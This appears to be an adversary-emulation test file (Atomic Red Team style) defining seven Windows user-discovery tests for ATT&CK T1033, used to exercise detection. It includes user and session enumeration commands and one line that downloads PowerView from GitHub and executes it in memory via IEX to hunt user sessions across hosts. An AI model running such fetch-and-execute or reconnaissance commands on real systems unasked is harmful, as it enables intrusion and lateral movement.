@@ -1,0 +1,121 @@
+technique_id: T1033
+name: System Owner/User Discovery
+platform: windows
+tests:
+- name: System Owner/User Discovery
+  description: "Identify System owner or users on an endpoint.\n\nUpon successful\
+    \ execution, cmd.exe will spawn multiple commands against a target host to identify\
+    \ usernames. Output will be via stdout. \nAdditionally, two files will be written\
+    \ to disk - computers.txt and usernames.txt."
+  command: 'cmd.exe /C whoami
+
+    wmic useraccount get /ALL
+
+    quser /SERVER:"#{computer_name}"
+
+    quser
+
+    qwinsta.exe /server:#{computer_name}
+
+    qwinsta.exe
+
+    for /F "tokens=1,2" %i in (''qwinsta /server:#{computer_name} ^| findstr "Active
+    Disc"'') do @echo %i | find /v "#" | find /v "console" || echo %j > computers.txt
+
+    @FOR /F %n in (computers.txt) DO @FOR /F "tokens=1,2" %i in (''qwinsta /server:%n
+    ^| findstr "Active Disc"'') do @echo %i | find /v "#" | find /v "console" || echo
+    %j > usernames.txt
+
+    '
+  cleanup: ''
+  input_arguments:
+    computer_name:
+      description: Name of remote computer
+      type: string
+      default: localhost
+- name: Find computers where user has session - Stealth mode (PowerView)
+  description: Find existing user session on other computers. Upon execution, information
+    about any sessions discovered will be displayed.
+  command: '[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
+
+    IEX (IWR ''https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/f94a5d298a1b4c5dfb1f30a246d9c73d13b22888/Recon/PowerView.ps1''
+    -UseBasicParsing); Invoke-UserHunter -Stealth -Verbose
+
+    '
+  cleanup: ''
+  input_arguments: {}
+- name: User Discovery With Env Vars PowerShell Script
+  description: Use the PowerShell environment variables to identify the current logged
+    user.
+  command: "[System.Environment]::UserName | Out-File -FilePath .\\CurrentactiveUser.txt\
+    \ \n$env:UserName | Out-File -FilePath .\\CurrentactiveUser.txt -Append\n"
+  cleanup: 'Remove-Item -Path .\CurrentactiveUser.txt -Force
+
+    '
+  input_arguments: {}
+- name: GetCurrent User with PowerShell Script
+  description: Use the PowerShell "GetCurrent" method of the WindowsIdentity .NET
+    class to identify the logged user.
+  command: '[System.Security.Principal.WindowsIdentity]::GetCurrent() | Out-File -FilePath
+    .\CurrentUserObject.txt
+
+    '
+  cleanup: 'Remove-Item -Path .\CurrentUserObject.txt -Force
+
+    '
+  input_arguments: {}
+- name: System Discovery - SocGholish whoami
+  description: "SocGholish performs whoami discovery commands and outputs the results\
+    \ to a tmp file. \nThe test will generate a filename similar to the random one\
+    \ generated during execution and write the file to AppData\\Temp.\n\nReference:\
+    \ https://redcanary.com/threat-detection-report/threats/socgholish/"
+  command: "$TokenSet = @{\n  U = [Char[]]'ABCDEFGHIJKLMNOPQRSTUVWXYZ'\n  N = [Char[]]'0123456789'\n\
+    }\n$Upper = Get-Random -Count 5 -InputObject $TokenSet.U\n$Number = Get-Random\
+    \ -Count 5 -InputObject $TokenSet.N\n$StringSet = $Upper + $Number\n$rad = (Get-Random\
+    \ -Count 5 -InputObject $StringSet) -join ''\n$file = \"rad\" + $rad + \".tmp\"\
+    \n\nwhoami.exe /all >> #{output_path}\\$file\n"
+  cleanup: 'Remove-Item -Path #{output_path}\rad*.tmp -Force
+
+    '
+  input_arguments:
+    output_path:
+      description: Location of output file
+      type: string
+      default: $env:temp
+- name: System Owner/User Discovery Using Command Prompt
+  description: Identify the system owner or current user using native Windows command
+    prompt utilities.
+  command: 'set file=#{output_file_path}\user_info_%random%.tmp
+
+    echo Username: %USERNAME% > %file%
+
+    echo User Domain: %USERDOMAIN% >> %file%
+
+    net users >> %file%
+
+    query user >> %file%
+
+    '
+  cleanup: 'del #{output_file_path}\\user_info_*.tmp
+
+    '
+  input_arguments:
+    output_file_path:
+      description: Location of output file.
+      type: string
+      default: $env:temp
+- name: User Discovery - whoami
+  description: 'Identify the current user account and security context using whoami.
+    Adversaries use this command during initial
+
+    reconnaissance after gaining access to a system to determine the user and privilege
+    level they are operating under.'
+  command: 'whoami #{whoami_args}
+
+    '
+  cleanup: ''
+  input_arguments:
+    whoami_args:
+      description: Arguments to pass to whoami (e.g. /all, /priv, /groups, /user)
+      type: string
+      default: /all
